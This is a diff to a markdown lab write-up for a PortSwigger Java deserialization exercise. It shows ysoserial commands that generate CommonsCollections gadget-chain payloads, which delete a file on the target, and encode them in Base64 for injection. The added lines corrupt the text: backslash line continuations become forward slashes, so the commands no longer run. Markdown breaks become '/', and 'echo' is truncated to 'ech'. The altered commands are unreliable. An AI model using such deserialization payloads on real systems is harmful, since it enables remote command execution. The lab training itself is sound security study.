@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Java Deserialization with Apache Commons notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: box-open
@@ -27,10 +27,10 @@ layout:
 
 {% embed URL="https://portswigger.net/web-security/deserialization/exploiting/lab-deserialization-exploiting-java-deserialization-with-apache-commons" %}
 
-This lab uses a session mechanism based on Java** serialization and loads the **Apache Commons Collections** library. \
+This lab uses a session mechanism based on Java** serialization and loads the **Apache Commons Collections** library. /
 Even without access to the source code, vulnerability can be exploited by using ** pre-built gadgets**.
 
-** Target:**\
+** Target:**/
 Inject a malicious serialized Java object to execute a remote command and delete the file:
 
 ```bash
@@ -73,7 +73,7 @@ update-alternatives --set java /usr/lib/jvm/java-11-openjdk-amd64/bin/java
 Start by testing an Apache Commons gadget chain:
 
 ```bash
-/usr/lib/jvm/java-11-openjdk-amd64/bin/java \
+/usr/lib/jvm/java-11-openjdk-amd64/bin/java /
 -jar ysoserial-all.jar CommonsCollections1 'rm  /home/carlos/morale.txt'
 ```
 
@@ -84,7 +84,7 @@ The command runs correctly on the local side, but the payload injected into the 
 Final generation of payload and encoding in Base64:
 
 ```bash
-/usr/lib/jvm/java-11-openjdk-amd64/bin/java \
+/usr/lib/jvm/java-11-openjdk-amd64/bin/java /
 -jar ysoserial-all.jar CommonsCollections1 'rm  /home/carlos/morale.txt'| base64 -w 0 ; echo
 ```
 
@@ -105,7 +105,7 @@ After several tests, the correct chain for this lab is:
 Final generation of payload and encoding in Base64:
 
 ```bash
-/usr/lib/jvm/java-11-openjdk-amd64/bin/java \
+/usr/lib/jvm/java-11-openjdk-amd64/bin/java /
 -jar ysoserial-all.jar CommonsCollections4 'rm  /home/carlos/morale.txt' | base64 -w 0 ; ech
 ```
 
